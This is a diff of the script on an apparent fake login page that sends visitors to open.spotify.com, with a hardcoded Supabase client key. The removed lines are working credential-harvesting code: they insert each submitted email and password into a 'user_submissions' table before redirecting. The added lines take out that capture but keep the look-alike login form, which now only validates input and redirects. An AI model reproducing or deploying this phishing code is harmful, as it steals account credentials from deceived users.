@@ -326,30 +326,72 @@
       const SUPABASE_KEY = "sb_publishable_F7BVqHIOY7aQD0MZYO3Wow_AbqVhq2g";
       const supabase = window.supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
 
-      const form = document.getElementById("loginForm");
-      const password = document.getElementById("password");
-      const notice = document.getElementById("notice");
+     const form = document.getElementById("loginForm");
+     const email = document.getElementById("email");
+    const code = document.getElementById("password");
+    const notice = document.getElementById("notice");
+    const button = form.querySelector('button[type="submit"]');
 
-      form.addEventListener("submit", async function (event) {
-        event.preventDefault();
-        const email = document.getElementById("email").value.trim();
-        if (!email || !password.value) {
-          notice.textContent = "Enter both your email and password.";
-          notice.classList.add("show");
-          return;
-        }
+    const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
 
-        const { error } = await supabase
-          .from("user_submissions")
-          .insert([{ email, password: password.value }]);
+    function showError(message) {
+      notice.textContent = message;
+      notice.classList.remove("success");
+      notice.classList.add("show");
+    }
 
-        if (error) {
-          notice.textContent = error.message;
-          notice.classList.add("show");
-        } else {
-          location.href = "https://open.spotify.com/";
-        }
-      });
+    function clearError() {
+      notice.textContent = "";
+      notice.classList.remove("show", "success");
+    }
+
+    function validateInputs() {
+      const emailValue = email.value.trim();
+      const codeValue = code.value.trim();
+
+      if (!emailValue && !codeValue) {
+        showError("Please complete both fields.");
+        return false;
+      }
+
+      if (!emailValue) {
+        showError("Email cannot be empty.");
+        return false;
+      }
+
+      if (!emailRegex.test(emailValue)) {
+        showError("Invalid email format.");
+        return false;
+      }
+
+      if (!codeValue) {
+        showError("Password cannot be empty.");
+        return false;
+      }
+
+      clearError();
+      return true;
+    }
+
+    form.addEventListener("submit", async (event) => {
+      event.preventDefault();
+
+      if (!validateInputs()) {
+        return;
+      }
+
+      button.disabled = true;
+      clearError();
+
+      try {
+        location.href = "https://open.spotify.com/";
+      } catch (error) {
+        showError(error.message);
+
+      } finally {
+        button.disabled = false;
+      }
+    });
     </script>
   </body>
 </html>
